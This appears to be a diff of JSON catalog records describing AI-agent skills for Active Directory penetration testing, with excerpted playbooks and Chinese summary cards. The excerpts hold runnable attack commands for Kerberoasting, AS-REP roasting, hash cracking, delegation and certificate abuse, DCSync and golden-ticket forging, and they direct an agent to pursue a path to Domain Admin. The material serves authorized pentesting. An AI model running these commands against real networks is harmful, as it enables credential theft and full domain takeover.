low-priv domain credential, relayed auth, or only network reachability?\n- **First questions**: what domain are you in, what are the lockout rules, is SMB signing enforced, is AD CS present, and what high-value principals or paths already exist?\n- **Immediate actions**: confirm domain context, collect the minimum graph/evidence needed to rank attack paths, then choose one path at a time.\n- **Tool-family direction**: start with AD graph/enumeration skills (`bloodhound`, `sharphound`, `powerview`, `enum4linux`); switch to credential attacks (`kerbrute`, `rubeus`, `impacket`) only after a path is justified; use lateral-movement tool skills (`crackmapexec`, `evil-winrm`, `impacket`) after a target and credential type are known.\n- **Escalation rule**: prefer the shortest confirmed privilege path over broad spraying or host-by-host movement.\n\n## Agent operating model\n\n```\nEntry point classification:\n  A. Shell on domain host (no creds yet) → Phase 1 → Phase 2\n  B. Low-privilege domain credential → Phase 2 directly\n  C. Network access only (no creds) → Phase 3 (NTLM relay/poisoning) first\n  D. Child domain compromised → Phase 7 (domain trust escalation)\n\nLoop:\n  1. Domain enumeration — map attack surface.\n  2. Credential attacks — obtain additional hashes/tickets.\n  3. NTLM relay & poisoning — capture and relay without cracking.\n  4. Certificate abuse — obtain domain auth via ADCS.\n  5. Lateral movement — reach high-value targets.\n  6. Domain dominance — DCSync, Golden/Silver/Diamond ticket, persistence.\n  7. Domain trust escalation — child-to-parent, cross-forest.\n\nShortest path: BloodHound path from current user to Domain Admin → execute that path.\n\nOPSEC noise levels (tag every command before execution):\n  QUIET    : LDAP/DNS queries, BloodHound stealth collection, Kerbrute enum, Snaffler targeted\n  MODERATE : Standard SMB/LDAP enum, Kerberoasting, AS-REP, Coercer, Inveigh/Responder\n  LOUD     : DCSync, PSExec (creates service), BloodHound -c All, Mimikatz on host, NoPac\n```\n\nDo not brute-force domain accounts blindly — AD lockout policies are common. Spray once with confirmed policy.\n\n---\n\n## Phase 1 — Domain enumeration\n\nMap the domain before attacking. BloodHound gives the full graph; PowerView for targeted queries.\n\n### No credentials yet, shell on a domain-joined *nix host\n\nBootstrap valid usernames before any other Phase 1/2 step.\n\n```bash\n/usr/sbin/realm list -a                       # confirm domain-joined + realm name\ngetent passwd <candidate_user>                # validate via NSS/SSSD, no auth needed\n```\n\nWith root, read the local SSSD cache directly for a full user/group list without any domain credential.\n\n→ Full technique: `references/ad-enumeration.md` §Domain user/group enumeration from a domain-joined *nix host.\n\n### BloodHound collection\n\n```powershell\n# SharpHound (on target, Windows)\n.\\SharpHound.exe -c All --zipfilename bh_data.zip\n\n# bloodhound-python (from attack host, Linux)\nbloodhound-python -u <user> -p <pass> -d <domain> -ns <dc_ip> -c All\n```\n\nImport zip into BloodHound. Key queries:\n- **Shortest path to DA**: `Shortest Paths to Domain Admins from Owned Principals`\n- **Kerberoastable users**: `List all Kerberoastable Accounts`\n- **AS-REP roastable**: `Find AS-REP Roastable Users`\n- **Unconstrained delegation**: `Find Computers with Unconstrained Delegation`\n- **LAPS**: `Find computers where LAPS is enabled`\n- **Owned → admin paths**: mark each compromised principal as Owned\n\nSee `offensive-tools/windows/bloodhound/`, `offensive-tools/windows/sharphound/`.\n\n### PowerView targeted queries\n\n```powershell\nImport-Module .\\PowerView.ps1\n\n# Domain context\nGet-Domain; Get-DomainController\nGet-DomainPolicy | Select -ExpandProperty SystemAccess  # lockout policy!\n\n# Users and groups\nGet-DomainUser -Properties samaccountname,memberof,useraccountcontrol,pwdlastset,lastlogon\nGet-DomainGroupMember \"Domain Admins\"\nGet-DomainGroupMember \"Enterprise Admins\"\n\n# Computers\nGet-DomainComputer -Properties dnshostname,operatingsystem,lastlogontimestamp\n\n# ACL abuse paths\nFind-InterestingDomainAcl -ResolveGUIDs | Where-Object {$_.IdentityReferenceName -match \"<username>\"}\n\n# Local admin enumeration (noisy — avoid unless targeted)\nFind-LocalAdminAccess\n```\n\nSee `offensive-tools/windows/powerview/`.\n\nValidate ACL edges before acting on them. BloodHound pathing is the starting point; live DACL confirmation prevents stale graph edges and helps choose the lowest-change proof path. Use `references/ad-acl-abuse.md` for rights-to-impact mapping and safe execution discipline.\n\n### enum4linux-ng (from Linux attack host)\n\n```bash\n# Full domain enumeration via SMB/RPC\nenum4linux-ng -A -u <user> -p <pass> <dc_ip>\n\n# Users, groups, shares, password policy\nenum4linux-ng -U -G -S -P -u <user> -p <pass> <dc_ip>\n```\n\nSee `offensive-tools/windows/enum4linux/`.\n\n→ Full enumeration patterns: `references/ad-enumeration.md`.\n\n---\n\n## Phase 2 — Credential attacks\n\n### Kerberoasting\n\nRequest TGS for service accounts → crack offline. Works with any valid domain user.\n\n```bash\n# impacket\nimpacket-GetUserSPNs domain.local/user:pass -dc-ip <dc_ip> -request -outputfile kerberoast.txt\n\n# rubeus (on target Windows)\n.\\Rubeus.exe kerberoast /outfile:kerberoast.txt /format:hashcat\n\n# Crack with hashcat (mode 13100)\nhashcat -m 13100 kerberoast.txt /path/to/rockyou.txt -r rules/best64.rule\n```\n\nHigh-value targets: SPN accounts with high privilege (check BloodHound → Kerberoastable).\n\n### AS-REP Roasting\n\nAccounts with `DONT_REQ_PREAUTH` set → get encrypted hash without authentication.\n\n```bash\n# impacket — no credentials needed\nimpacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip <dc_ip> -format hashcat -outputfile asrep.txt\n\n# impacket — with credentials (enumerate automatically)\nimpacket-GetNPUsers domain.local/user:pass -dc-ip <dc_ip> -request -format hashcat -outputfile asrep.txt\n\n# rubeus (on target)\n.\\Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt\n\n# Crack with hashcat (mode 18200)\nhashcat -m 18200 asrep.txt /path/to/rockyou",
+      "card": {
+        "title_zh": "AD攻击路径决策",
+        "purpose_zh": "面向已进入域环境的授权评估，按证据优先原则在LDAP/SMB/Kerberos、BloodHound图、ADCS、NTLM中继、ACL与信任路径之间选择最短确认路径，从低权凭据推进到域控。",
+        "does": [
+          "按入口状态分类（域主机shell、低权域凭据、仅网络可达、子域失陷）选择阶段",
+          "用BloodHound/SharpHound、PowerView、enum4linux-ng做域枚举与ACL路径查询",
+          "执行Kerberoasting与AS-REP Roasting并给出hashcat离线破解命令",
+          "规划NTLM中继与投毒、ADCS证书滥用、横向移动与DCSync等阶段",
+          "为每条命令标注QUIET/MODERATE/LOUD噪声等级并强调先验证ACL再行动",
+          "要求先检索资料与记录搜索过程，再判定路径是否可行"
+        ],
+        "inputs": [
+          "域内主机shell或低权域用户凭据",
+          "被中继的认证或仅网络可达DC端口（88/389/445/636）",
+          "用户名列表、哈希或票据",
+          "域控IP、域名与DNS信息"
+        ],
+        "outputs": [
+          "攻击路径排序与最短路径建议",
+          "BloodHound采集zip与关键查询结果",
+          "Kerberoast/AS-REP哈希文件供离线破解",
+          "ACL滥用与信任升级的验证记录"
+        ],
+        "scenarios": [
+          "红队或渗透测试中的AD攻击路径文档化",
+          "从域内低权凭据评估提权至域管的最短路径",
+          "验证GenericAll、WriteDacl等ACL权限路径",
+          "评估ADCS、NTLM中继与委派配置风险"
+        ],
+        "prerequisites": [
+          "Windows Active Directory环境，多数阶段需域认证上下文",
+          "可访问DC的Kerberos/LDAP/SMB/LDAPS端口",
+          "具备BloodHound、PowerView、impacket、Rubeus、hashcat等工具",
+          "已确认域锁定策略，避免盲目爆破"
+        ],
+        "limits": [
+          "原文未给出具体平台宿主或安装步骤",
+          "多数操作需域内立足点，纯外部场景仅覆盖中继阶段",
+          "依赖外部参考文件与工具目录，正文仅为流程与命令示例",
+          "明确禁止无策略依据的盲目口令喷洒"
+        ],
+        "hosts": [
+          "未说明"
+        ],
+        "risk_flags": [
+          "shell",
+          "network",
+          "writes_files"
+        ],
+        "tags": [
+          "安全",
+          "运维部署",
+          "调研"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Goal: move from **domain foothold or low-privilege credential to domain dominance** via the shortest confirmed path."
+          },
+          {
+            "field": "does",
+            "quote": "Shortest path: BloodHound path from current user to Domain Admin → execute that path."
+          },
+          {
+            "field": "does",
+            "quote": "Request TGS for service accounts → crack offline. Works with any valid domain user."
+          },
+          {
+            "field": "does",
+            "quote": "Accounts with `DONT_REQ_PREAUTH` set → get encrypted hash without authentication."
+          },
+          {
+            "field": "does",
+            "quote": "OPSEC noise levels (tag every command before execution):"
+          },
+          {
+            "field": "does",
+            "quote": "Validate ACL edges before acting on them."
+          },
+          {
+            "field": "prerequisites",
+            "quote": "compatibility: \"Windows Active Directory environments; domain auth context required for most phases.\""
+          },
+          {
+            "field": "prerequisites",
+            "quote": "Network access to DC ports (88/Kerberos, 389/LDAP, 445/SMB, 636/LDAPS)."
+          },
+          {
+            "field": "limits",
+            "quote": "Do not brute-force domain accounts blindly — AD lockout policies are common. Spray once with confirmed policy."
+          },
+          {
+            "field": "limits",
+            "quote": "→ Full technique: `references/ad-enumeration.md` §Domain user/group enumeration from a domain-joined *nix host."
+          },
+          {
+            "field": "risk_flags",
+            "quote": "enum4linux-ng -A -u <user> -p <pass> <dc_ip>"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "impacket-GetUserSPNs domain.local/user:pass -dc-ip <dc_ip> -request -outputfile kerberoast.txt"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "bloodhound-python -u <user> -p <pass> -d <domain> -ns <dc_ip> -c All"
+          },
+          {
+            "field": "tags",
+            "quote": "category: offensive-techniques"
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-pentest-full--performing-active-directory-penetration-test/SKILL.md",
+      "blob_sha": "340582d276eac76ff618560064f837566511e63b",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-pentest-full--performing-active-directory-penetration-test/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "performing-active-directory-penetration-test",
+        "description": "Conduct a focused Active Directory penetration test using BloodHound,"
+      },
+      "excerpt": "---\nname: performing-active-directory-penetration-test\ndescription: Conduct a focused Active Directory penetration test using BloodHound,\n  Impacket, Certipy, Rubeus, and NetExec to enumerate domain objects, discover attack\n  paths, exploit Kerberos weaknesses, escalate privileges via ADCS/DCSync, and demonstrate\n  domain compromise. Use when running an authorized AD pentest from a standard domain\n  user foothold toward Domain Admin or Enterprise Admin.\ndomain: cybersecurity\nsubdomain: penetration-testing\ntags:\n- active-directory\n- BloodHound\n- Kerberoasting\n- Impacket\n- DCSync\n- ADCS\n- domain-compromise\n- privilege-escalation\nversion: '1.0'\nauthor: mahipal\nlicense: Apache-2.0\nnist_csf:\n- ID.RA-01\n- ID.RA-06\n- GV.OV-02\n- DE.AE-07\nmitre_attack:\n- T1595\n- T1190\n- T1059\n- T1078\n- T1068\n---\n\n# Performing Active Directory Penetration Test\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Overview\n\nActive Directory (AD) penetration testing targets the central identity and access management system used by over 95% of Fortune 500 companies. The test identifies misconfigurations, weak credentials, dangerous delegation settings, vulnerable certificate templates, and attack paths that enable an attacker to escalate from a standard domain user to Domain Admin or Enterprise Admin.\n\n\n## When to Use\n\n- When conducting security assessments that involve performing active directory penetration test\n- When following incident response procedures for related security events\n- When performing scheduled security testing or auditing activities\n- When validating security controls through hands-on testing\n\n## Prerequisites\n\n- Standard domain user credentials (minimum starting point)\n- Network access to domain controllers (LDAP/389, Kerberos/88, SMB/445, DNS/53)\n- Tools: BloodHound, Impacket, Certipy, Rubeus, NetExec, Mimikatz\n- Kali Linux or Windows attack machine with domain access\n\n## Phase 1 — AD Enumeration\n\n### Domain Information Gathering\n\n```bash\n# Basic domain enumeration\nnetexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --groups\nnetexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --users\n\n# LDAP enumeration — domain controllers\nldapsearch -x -H ldap://10.0.0.5 -D \"testuser@corp.local\" -w \"Password123\" \\\n  -b \"OU=Domain Controllers,DC=corp,DC=local\" \"(objectClass=computer)\" dNSHostName\n\n# Enumerate trust relationships\nnetexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --trusts\n\n# Enumerate domain password policy\nnetexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --pass-pol\n\n# Enumerate Group Policy Objects\nnetexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --gpp-passwords\n\n# Find computers with unconstrained delegation\nldapsearch -x -H ldap://10.0.0.5 -D \"testuser@corp.local\" -w \"Password123\" \\\n  -b \"DC=corp,DC=local\" \"(&(objectCategory=computer)(userAccountControl:1.2.840.113556.1.4.803:=524288))\" \\\n  dNSHostName\n\n# Find users with constrained delegation\nldapsearch -x -H ldap://10.0.0.5 -D \"testuser@corp.local\" -w \"Password123\" \\\n  -b \"DC=corp,DC=local\" \"(&(objectCategory=user)(msds-allowedtodelegateto=*))\" \\\n  sAMAccountName msds-allowedtodelegateto\n\n# Enumerate LAPS\nnetexec ldap 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local -M laps\n```\n\n### BloodHound Attack Path Analysis\n\n```bash\n# Collect all BloodHound data\nbloodhound-python -u 'testuser' -p 'Password123' -d corp.local \\\n  -ns 10.0.0.5 -c all --zip\n\n# Alternative: SharpHound from Windows\n.\\SharpHound.exe -c All --zipfilename bloodhound_data.zip\n\n# Start BloodHound\nsudo neo4j start\nbloodhound --no-sandbox\n\n# Key Cypher queries in BloodHound:\n# - Shortest path to Domain Admin\n# - Find Kerberoastable users\n# - Find AS-REP Roastable users\n# - Find users with DCSync rights\n# - Find shortest path from owned principals\n# - Find computers where Domain Users are local admin\n```\n\n### Service Account Discovery\n\n```bash\n# Find service accounts with SPNs (Kerberoastable)\nimpacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5\n\n# Find accounts without Kerberos pre-authentication\nimpacket-GetNPUsers 'corp.local/' -usersfile domain_users.txt \\\n  -dc-ip 10.0.0.5 -format hashcat\n\n# Find managed service accounts\nldapsearch -x -H ldap://10.0.0.5 -D \"testuser@corp.local\" -w \"Password123\" \\\n  -b \"DC=corp,DC=local\" \"(objectClass=msDS-GroupManagedServiceAccount)\" \\\n  sAMAccountName msDS-GroupMSAMembership\n```\n\n## Phase 2 — Kerberos Attacks\n\n### Kerberoasting\n\n```bash\n# Extract TGS tickets for service accounts\nimpacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5 \\\n  -outputfile kerberoast.txt -request\n\n# Crack with Hashcat (mode 13100 for Kerberos 5 TGS-REP etype 23)\nhashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt \\\n  -r /usr/share/hashcat/rules/best64.rule --force\n\n# Targeted Kerberoasting with Rubeus (Windows)\n.\\Rubeus.exe kerberoast /user:svc_sql /outfile:svc_sql_tgs.txt\n```\n\n### AS-REP Roasting\n\n```bash\n# Target accounts without pre-authentication\nimpacket-GetNPUsers 'corp.local/' -usersfile users.txt -dc-ip 10.0.0.5 \\\n  -outputfile asrep.txt -format hashcat\n\n# Crack AS-REP hashes (mode 18200)\nhashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt\n```\n\n### Kerberos Delegation Attacks\n\n```bash\n# Unconstrained delegation — extract TGTs from memory\n# If you compromise a host with unconstrained delegation:\n.\\Rubeus.exe monitor /interval:5 /nowrap\n# Force authentication from DC using PrinterBug/SpoolSample\n.\\SpoolSample.exe DC01.corp.local YOURHOST.corp.local\n.\\Rubeus.exe ptt /ticket:<base64_ticket>\n\n# Constrained delegation — S4U abuse\nimpacket-getST 'corp.local/svc_web:WebPass123' -spn 'CIFS/fileserver.corp.local' \\\n  -dc-ip 10.0.0.5 -impersonate administrator\nexport KRB5CCNAME=administrator.ccache\nimpacket-psexec 'corp.local/administrator@fileserver.corp.local' -k -no-pass\n\n# Resource-Based Constrained Delegation (RBCD)\nimpacket-addcomputer 'corp.local/testuser:Password123' -computer-name 'EVIL$' \\\n  -computer-pass 'EvilPass123' -dc-ip 10.0.0.5\npython3 rbcd.py -delegate-to 'TARGET$' -delegate-from 'EVIL$' \\\n  -dc-ip 10.0.0.5 'corp.local/testuser:Password123'\nimpacket-getST 'corp.local/EVIL$:EvilPass123' -spn 'CIFS/target.corp.local' \\\n  -impersonate administrator -dc-ip 10.0.0.5\n```\n\n## Phase 3 — ADCS (Active Directory Certificate Services) Attacks\n\n```bash\n# Enumerate ADCS with Certipy\ncertipy find -u 'testuser@corp.local' -p 'Password123' -dc-ip 10.0.0.5 \\\n  -vulnerable -stdout\n\n# ESC1 — Vulnerable certificate template (enrollee can specify SAN)\ncertipy req -u 'testuser@corp.local' -p 'Password123' \\\n  -target ca.corp.local -ca CORP-CA \\\n  -template VulnerableWebServer -upn administrator@corp.local\n\n# Authenticate with the certificate\ncertipy auth -pfx administrator.pfx -dc-ip 10.0.0.5\n\n# ESC4 — Template ACL misconfiguration\n# Modify template to enable ESC1 conditions, then exploit as above\n\n# ESC6 — EDITF_ATTRIBUTESUBJECTALTNAME2 flag on CA\ncertipy req -u 'testuser@corp.local' -p 'Password123' \\\n  -target ca.corp.local -ca CORP-CA \\\n  -template User -upn administrator@corp.local\n\n# ESC8 — NTLM relay to HTTP enrollment endpoint\ncertipy relay -target 'http://ca.corp.local/certsrv/certfnsh.asp' \\\n  -template DomainController\n```\n\n## Phase 4 — Domain Privilege Escalation\n\n### DCSync Attack\n\n```bash\n# DCSync — extract all domain hashes (requires replication rights)\nimpacket-secretsdump 'corp.local/domainadmin:DAPass@10.0.0.5' -just-dc\n\n# DCSync specific user\nimpacket-secretsdump 'corp.local/domainadmin:DAPass@10.0.0.5' \\\n  -just-dc-user krbtgt\n\n# With Mimikatz (Windows)\nmimikatz# lsadump::dcsync /domain:corp.local /user:krbtgt\n```\n\n### Golden Ticket\n\n```bash\n# Create Golden Ticket (requires krbtgt hash and domain SID)\nimpacket-ticketer -nthash <krbtgt_nthash> -domain-sid S-1-5-21-... \\\n  -domain corp.local administrator\nexport KRB5C",
+      "card": null
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-recon--ad-recon/SKILL.md",
+      "blob_sha": "045f2bc822d0ef90d28ada844c33600314c3ad82",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-recon--ad-recon/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "ad-recon",
+        "description": "Active Directory reconnaissance skill — host discovery and comprehensive AD enumeration. Activate when the user wants to map an AD environment, enumerate users, groups, shares, trusts, SPNs, or BloodHound data before attacking. Also activate for phrases like \"map the domain\", \"enumerate AD\", \"find AD users\", \"collect BloodHound data\", or any variation of \"start an AD pentest\" on a domain target. Outputs feed directly into the ad-exploitation skill."
+      },
+      "excerpt": "---\nname: ad-recon\ndescription: >\n  Active Directory reconnaissance skill — host discovery and comprehensive AD enumeration.\n  Activate when the user wants to map an AD environment, enumerate users, groups, shares,\n  trusts, SPNs, or BloodHound data before attacking. Also activate for phrases like \"map the\n  domain\", \"enumerate AD\", \"find AD users\", \"collect BloodHound data\", or any variation of\n  \"start an AD pentest\" on a domain target. Outputs feed directly into the ad-exploitation skill.\ndomain: active-directory\ntags: [active-directory, enumeration, bloodhound, ldap, smb, kerbrute, ad-recon, impacket]\n---\n\n# AD Recon — Host Discovery & Enumeration Kill Chain\n\n**Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**\n\n## Architecture\n\n```\nscripts/\n├── common_ad.sh    # Shared functions (logging, has_tool, phase_done, emit_summary)\n└── ad_enum.sh      # PHASES 1-2: host discovery + unauthenticated + authenticated enumeration\n```\n\nEach script:\n- Accepts `<DC_IP> <DOMAIN> <OUT> [USERNAME] [PASSWORD_OR_HASH] [--phase=N]` as args\n- Uses checkpoints (`.phase_X.done`) — re-run safely without repeating completed phases\n- Emits a JSON summary via `---AD_SUMMARY_JSON---` markers for Claude to parse\n- Handles missing tools gracefully — skips with warning, never crashes\n\n---\n\n## Initial Setup — Gather Required Information\n\nBefore running anything, ensure you have:\n\n```\nDC_IP    = IP of the Domain Controller (e.g., 192.168.1.10)\nDOMAIN   = FQDN of the domain (e.g., corp.local)\nUSERNAME = domain user (optional — Phases 1 and 2 work unauthenticated)\nPASSWORD = plaintext password (optional)\nNTLM_HASH = LM:NT hash (optional, alternative to password)\n```\n\nIf any of these are unknown, ask the user before proceeding.\n\n```bash\nDC_IP=\"10.10.10.100\"\nDOMAIN=\"corp.local\"\nUSERNAME=\"\"        # leave empty for unauthenticated phases\nPASSWORD=\"\"        # leave empty if using hash\nNTLM_HASH=\"\"       # format: LM:NT or just :NT\n\nPROJECT=$(echo \"$DOMAIN\" | sed 's/\\./-/g' | tr '[:upper:]' '[:lower:]')\nOUT=\"$(pwd)/$PROJECT\"\nSCRIPTS=\"$HOME/.claude/skills/ad-recon/scripts\"\n\nmkdir -p \"$OUT\"/{enum,hashes,bloodhound}\n```\n\nCreate progress tasks with TaskCreate:\n```\n\"PHASE 1 — Host Discovery & Service Scan\"\n\"PHASE 2 — Unauthenticated Enumeration (null sessions, LDAP, kerbrute)\"\n\"PHASE 2auth — Authenticated Enumeration (ldapdomaindump, BloodHound, SPN/AS-REP lists)\"\n\"PHASE 3 — Report & Attack Surface Summary\"\n```\n\nMark each task `in_progress` when starting, `completed` when done.\n\n---\n\n## Tool Priority\n\n### 1. CLI — always first\n```\nnmap / rustscan          — host and port discovery\nenum4linux-ng            — SMB/LDAP null session enumeration (preferred over enum4linux)\nrpcclient                — null session: user/group enumeration\nsmbclient                — null session: share listing\nldapsearch               — anonymous LDAP bind, base DN discovery\nkerbrute                 — user enumeration via Kerberos pre-auth (no account needed)\ncrackmapexec / netexec   — credential validation, SMB/LDAP/WinRM enumeration\nldapdomaindump           — full LDAP dump (requires valid creds)\nbloodhound-python        — AD graph data collection (requires valid creds)\nimpacket-GetNPUsers      — identify AS-REP roastable accounts\nimpacket-GetUserSPNs     — identify Kerberoastable SPNs\n```\n\n### 2. MCPs (when available)\n```\nmcp__hexstrike-ai__*     — nmap_scan, enum4linux_ng_advanced, netexec_scan, rpcclient_enumeration, nbtscan_netbios\nmcp__Notion__*           — publish final recon report\n```\n\n### 3. Manual fallbacks (no tools required)\n```bash\nrpcclient -U \"\" -N <DC_IP> -c \"enumdomusers\"\nldapsearch -x -H ldap://<DC_IP> -b \"\" -s base namingContexts\nsmbclient -L //<DC_IP> -N\n```\n\n---\n\n## Operational Rules\n\n- **Never install tools** without explicit permission\n- **Connectivity first**: always verify `ping -c 1 $DC_IP` before running scripts\n- **Lockout awareness**: kerbrute user enumeration does NOT attempt passwords — safe to run\n- **Password spraying is NOT part of this skill** — that belongs in ad-exploitation\n- **BloodHound collection** can be noisy — warn user before running in sensitive environments\n- **Kerberos time skew**: if Kerberos errors occur, sync clock with `sudo ntpdate $DC_IP`\n- **Windows commands**: PowerShell/net/cmd commands run on Windows targets only — present clearly labeled as \"run on target\"\n\n---\n\n## PHASE 1 — Host Discovery & Service Scan\n\n```bash\nbash \"$SCRIPTS/ad_enum.sh\" \"$DC_IP\" \"$DOMAIN\" \"$OUT\" --phase=1\n```\n\n**What it runs:**\n- `ping -c 1 $DC_IP` — connectivity check\n- nmap ping sweep of `/24` around DC_IP (finds other DCs, servers, workstations)\n- nmap service scan of DC_IP on AD-critical ports: `53, 88, 135, 139, 389, 445, 464, 593, 636, 1433, 3268, 3269, 3389, 5985, 5986, 9389`\n- rustscan fast full port scan if available\n\nRead JSON summary. Flag key ports and note potential attack paths:\n\n| Port | Service | Attack implication |\n|------|---------|-------------------|\n| 88 | Kerberos | AS-REP Roasting, Kerberoasting |\n| 389/636 | LDAP/LDAPS | enumeration, BloodHound |\n| 445 | SMB | null sessions, pass-the-hash, relay |\n| 5985/5986 | WinRM | evil-winrm lateral movement |\n| 3389 | RDP | xfreerdp/rdesktop |\n| 1433 | MSSQL | xp_cmdshell, linked servers |\n\nOutput: `$OUT/enum/nmap_dc.txt`, `$OUT/enum/live_hosts.txt`\n\n---\n\n## PHASE 2 — Unauthenticated Enumeration\n\n```bash\nbash \"$SCRIPTS/ad_enum.sh\" \"$DC_IP\" \"$DOMAIN\" \"$OUT\" --phase=2\n```\n\n**What it runs:**\n\n### Null sessions\n- `enum4linux-ng -A` — users, groups, shares, password policy, OS info\n- `rpcclient -U \"\" -N` — `enumdomusers`, `enumdomgroups`, `querydominfo`\n- `smbclient -L //<DC_IP> -N` — list shares\n- Extract usernames → `$OUT/enum/users_rpcclient.txt`\n\n### LDAP anonymous bind\n- `ldapsearch -x -H ldap://$DC_IP -b \"\" -s base namingContexts`\n- Identify base DN, available naming contexts\n- Output: `$OUT/enum/ldap_anon.txt`\n\n### Kerbrute user enumeration\n- Searches common SecLists userlist paths automatically\n- `kerbrute userenum -d $DOMAIN --dc $DC_IP <userlist>`\n- Extracts valid usernames → `$OUT/enum/users.txt`\n- **Note:** this only checks if users exist — no password attempts\n\nRead JSON summary. Report total users found and password policy (lockout threshold matters for Phase 1 of ad-exploitation).\n\nOutput: `$OUT/enum/users.txt` — this file feeds directly into ad-exploitation Phase 1 (AS-REP Roasting).\n\n---\n\n## PHASE 2auth — Authenticated Enumeration\n\nRequires `USERNAME` + `PASSWORD` or `NTLM_HASH`.\n\n```bash\nbash \"$SCRIPTS/ad_enum.sh\" \"$DC_IP\" \"$DOMAIN\" \"$OUT\" \"$USERNAME\" \"$PASSWORD\" --phase=2auth\n# OR with hash:\nbash \"$SCRIPTS/ad_enum.sh\" \"$DC_IP\" \"$DOMAIN\" \"$OUT\" \"$USERNAME\" \"$NTLM_HASH\" --phase=2auth\n```\n\n**What it runs:**\n\n### Credential validation\n- crackmapexec/netexec: `smb $DC_IP -u $USERNAME -p $PASSWORD`\n- Confirms creds are valid before proceeding\n\n### Full LDAP data collection\n- `ldapdomaindump` — dumps all users, groups, computers, GPOs, trusts to `$OUT/enum/ldap/`\n- Key files: `domain_users.html`, `domain_groups.html`, `domain_computers.html`, `domain_trusts.html`\n\n### BloodHound data collection\n- `bloodhound-python -d $DOMAIN -u $USERNAME -p $PASSWORD -dc $DC_IP -c All --zip`\n- Output: `$OUT/bloodhound/*.zip` — import into BloodHound GUI for attack path analysis\n- If bloodhound-python not available → suggest SharpHound.exe on Windows target\n\n### Attack candidate identification\n- `impacket-GetNPUsers` — accounts with `UF_DONT_REQUIRE_PREAUTH` (AS-REP roastable) → `$OUT/hashes/asrep_hashes.txt`\n- `impacket-GetUserSPNs` — accounts with SPNs (Kerberoastable) → `$OUT/hashes/kerberoast_hashes.txt`\n\nRead JSON summary. Flag:\n- Number of AS-REP roastable accounts (exploitable without knowing any password)\n- Number of Kerberoastable SPNs\n- BloodHound zip ready for import\n\n---\n\n## PHASE 3 — Report & Attack Surface Summary\n",
+      "card": {
+        "title_zh": "AD侦察枚举",
+        "purpose_zh": "对Active Directory环境做主机发现与全面枚举：用户、组、共享、信任、SPN及BloodHound数据，为后续AD攻击技能提供输入。",
+        "does": [
+          "执行主机发现与AD关键端口服务扫描",
+          "进行未认证枚举：空会话、匿名LDAP、kerbrute用户名枚举",
+          "用有效凭据做认证枚举：ldapdomaindump与BloodHound数据收集",
+          "识别AS-REP可爆破账户与Kerberoastable SPN",
+          "通过检查点机制分阶段安全重跑并输出JSON摘要",
+          "汇总攻击面并生成侦察报告"
+        ],
+        "inputs": [
+          "域控IP（DC_IP）",
+          "域名FQDN（DOMAIN）",
+          "输出目录（OUT）",
+          "可选：域用户名",
+          "可选：明文密码或NTLM哈希",
+          "可选：阶段参数--phase"
+        ],
+        "outputs": [
+          "nmap扫描结果与存活主机列表",
+          "rpcclient/kerbrute提取的用户名列表",
+          "匿名LDAP命名上下文结果",
+          "ldapdomaindump的LDAP数据文件",
+          "BloodHound zip数据包",
+          "AS-REP与Kerberoast哈希文件",
+          "JSON摘要与侦察报告"
+        ],
+        "scenarios": [
+          "在域目标上启动AD渗透测试前的环境测绘",
+          "枚举AD用户、组、共享与信任关系",
+          "收集BloodHound数据用于攻击路径分析",
+          "发现AS-REP可爆破与Kerberoastable账户",
+          "验证域凭据有效性并评估攻击面"
+        ],
+        "prerequisites": [
+          "已知域控IP与域名，未知时需先询问用户",
+          "认证阶段需有效用户名加密码或NTLM哈希",
+          "需安装nmap、enum4linux-ng、rpcclient、smbclient、ldapsearch、kerbrute、netexec、ldapdomaindump、bloodhound-python、impacket等工具",
+          "运行脚本前需先验证与域控的连通性"
+        ],
+        "limits": [
+          "不包含密码喷洒，属于ad-exploitation技能",
+          "未经明确许可不得安装工具",
+          "BloodHound收集可能产生较大噪声，敏感环境需先警告用户",
+          "kerbrute仅验证用户是否存在，不尝试密码",
+          "Kerberos报错时需同步时钟",
+          "Windows命令仅在目标机上运行并需明确标注"
+        ],
+        "hosts": [
+          "claude-code"
+        ],
+        "risk_flags": [
+          "shell",
+          "network",
+          "writes_files"
+        ],
+        "tags": [
+          "安全",
+          "调研",
+          "自动化"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Active Directory reconnaissance skill — host discovery and comprehensive AD enumeration."
+          },
+          {
+            "field": "purpose_zh",
+            "quote": "Outputs feed directly into the ad-exploitation skill."
+          },
+          {
+            "field": "does",
